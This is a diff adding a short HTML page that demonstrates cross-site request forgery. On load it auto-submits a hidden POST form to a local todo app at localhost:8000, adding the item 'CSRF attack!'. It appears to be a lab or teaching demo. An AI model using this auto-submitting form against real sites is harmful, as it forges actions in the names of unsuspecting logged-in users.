@@ -1,0 +1,8 @@
+<!DOCTYPE html>
+<html>
+  <body onload="document.csrfForm.submit()">
+    <form action="http://localhost:8000/add/" method="POST" name="csrfForm">
+      <input type="hidden" name="todo_item" value="CSRF attack!" />
+    </form>
+  </body>
+</html>
